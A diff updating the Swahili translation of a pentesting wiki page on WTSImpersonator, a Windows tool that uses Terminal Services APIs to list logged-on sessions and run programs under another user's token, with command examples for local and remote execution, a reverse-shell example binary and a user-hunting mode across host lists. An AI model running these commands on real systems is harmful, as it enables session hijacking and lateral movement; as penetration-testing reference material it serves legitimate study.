@@ -1,55 +1,57 @@
-# WTS Impersonator
+# <span class="translation-source-anchor" id="wts-impersonator"></span>Mwigaji wa WTS
 
 {{#include ../../banners/hacktricks-training.md}}
 
-**WTSImpersonator**, na Omri Baso, hutumia Windows Terminal Services APIs zinazofichuliwa kupitia named pipe ya RPC `\\pipe\LSM_API_service` ili kuorodhesha sessions za watumiaji walioingia na kuanzisha process kwa kutumia token ya mtumiaji aliyechaguliwa. Inasaidia kuorodhesha na kutekeleza locally, pamoja na workflows za remote zinazotegemea service.<sup>[[1]](#references)</sup>
+**WTSImpersonator**, iliyoundwa na Omri Baso, hutumia API za Windows Terminal Services zinazopatikana kupitia bomba la RPC lenye jina `\\pipe\LSM_API_service` ili kuorodhesha vipindi vya watumiaji walioingia na kuanzisha mchakato kwa kutumia tokeni ya mtumiaji aliyechaguliwa. Inasaidia kuorodhesha na kutekeleza shughuli kwenye kompyuta ya ndani, pamoja na utiririshaji wa kazi wa mbali unaotegemea huduma.<sup>[[1]](#references)</sup>
 
-## Utendaji wa msingi
+## <span class="translation-source-anchor" id="core-functionality"></span>Utendaji mkuu
 
-Mtiririko wake wa local execution hutumia mfuatano ufuatao wa API:<sup>[[1]](#references)[[2]](#references)</sup>
+Mtiririko wake wa utekelezaji wa ndani hutumia mfuatano ufuatao wa API:<sup>[[1]](#references)[[2]](#references)</sup>
+
 ```text
 WTSEnumerateSessionsA → WTSQuerySessionInformationA → WTSQueryUserToken → CreateProcessAsUserW
 ```
-## Modules na matumizi
 
-- **Kuhesabu users:** Tool inaweza kuhesabu sessions kwenye host ya ndani au ya mbali.
+## <span class="translation-source-anchor" id="modules-and-usage"></span>Moduli na matumizi
 
-- Kwenye host ya ndani:
-```bash
-.\WTSImpersonator.exe -m enum
-```
-- Kwenye host ya mbali, bainisha anwani ya IP au hostname:
-```bash
-.\WTSImpersonator.exe -m enum -s 192.168.40.131
-```
+- **Orodhesha watumiaji:** Zana hii inaweza kuorodhesha vipindi kwenye seva pangishi ya ndani au ya mbali.
 
-- **Kutekeleza commands:** Modules za `exec` na `exec-remote` zinahitaji service context. Microsoft inaeleza kuwa `WTSQueryUserToken` inahitaji caller kuendeshwa kama `LocalSystem` akiwa na privilege ya `SE_TCB_NAME`.<sup>[[2]](#references)</sup>
+  - Locally:
+    ```bash
+    .\WTSImpersonator.exe -m enum
+    ```
+  - Kwa seva pangishi ya mbali, bainisha anwani ya IP au jina la seva pangishi:
+    ```bash
+    .\WTSImpersonator.exe -m enum -s 192.168.40.131
+    ```
 
-- Utekelezaji wa command kwenye host ya ndani:
-```bash
-.\WTSImpersonator.exe -m exec -s 3 -c C:\Windows\System32\cmd.exe
-```
-- PsExec inaweza kuanzisha command prompt ya `LocalSystem` kwa ajili ya testing:
-```bash
-.\PsExec64.exe -accepteula -s cmd.exe
-```
+- **Tekeleza amri:** Moduli za `exec` na `exec-remote` zinahitaji muktadha wa huduma. Microsoft inaeleza kuwa `WTSQueryUserToken` inahitaji mpigaji aendeshe kama `LocalSystem` akiwa na ruhusa ya `SE_TCB_NAME`.<sup>[[2]](#references)</sup>
 
-- **Utekelezaji wa command kwenye host ya mbali:** Mode ya remote huunda service kwenye target kwa workflow inayofanana na PsExec, hivyo inahitaji rights za kusakinisha na kuanzisha service hiyo.<sup>[[1]](#references)</sup>
+  - Utekelezaji wa amri za ndani:
+    ```bash
+    .\WTSImpersonator.exe -m exec -s 3 -c C:\Windows\System32\cmd.exe
+    ```
+  - PsExec inaweza kuanzisha kidokezo cha amri cha `LocalSystem` kwa ajili ya majaribio:
+    ```bash
+    .\PsExec64.exe -accepteula -s cmd.exe
+    ```
 
-- Mfano:
-```bash
-.\WTSImpersonator.exe -m exec-remote -s 192.168.40.129 -c .\SimpleReverseShellExample.exe -sp .\WTSService.exe -id 2
-```
+- **Utekelezaji wa amri za mbali:** Hali ya mbali huunda huduma kwenye lengwa kwa mtiririko wa kazi unaofanana na PsExec, hivyo inahitaji ruhusa za kusakinisha na kuanzisha huduma hiyo.<sup>[[1]](#references)</sup>
 
-- **Kuwasaka users:** Module ya `user-hunter` hutafuta session ya user aliyetajwa kwenye orodha ya hosts na kujaribu kutekeleza program iliyotolewa katika context hiyo.<sup>[[1]](#references)</sup>
-- Mfano wa matumizi:
-```bash
-.\WTSImpersonator.exe -m user-hunter -uh DOMAIN/USER -ipl .\IPsList.txt -c .\ExeToExecute.exe -sp .\WTServiceBinary.exe
-```
+  - Example:
+    ```bash
+    .\WTSImpersonator.exe -m exec-remote -s 192.168.40.129 -c .\SimpleReverseShellExample.exe -sp .\WTSService.exe -id 2
+    ```
+
+- **Utafutaji wa watumiaji:** Moduli ya `user-hunter` hutafuta katika orodha ya seva pangishi kipindi cha mtumiaji aliyetajwa na kujaribu kutekeleza programu iliyotolewa katika muktadha huo.<sup>[[1]](#references)</sup>
+  - Mfano wa matumizi:
+    ```bash
+    .\WTSImpersonator.exe -m user-hunter -uh DOMAIN/USER -ipl .\IPsList.txt -c .\ExeToExecute.exe -sp .\WTServiceBinary.exe
+    ```
 
 ## <span class="translation-source-anchor" id="references"></span>Marejeleo
 
 - [1] [OmriBaso/WTSImpersonator](https://github.com/OmriBaso/WTSImpersonator)
-- [2] [Microsoft: function ya `WTSQueryUserToken`](https://learn.microsoft.com/en-us/windows/win32/api/wtsapi32/nf-wtsapi32-wtsqueryusertoken)
+- [2] [Microsoft: kitendakazi cha `WTSQueryUserToken`](https://learn.microsoft.com/en-us/windows/win32/api/wtsapi32/nf-wtsapi32-wtsqueryusertoken)
 
 {{#include ../../banners/hacktricks-training.md}}
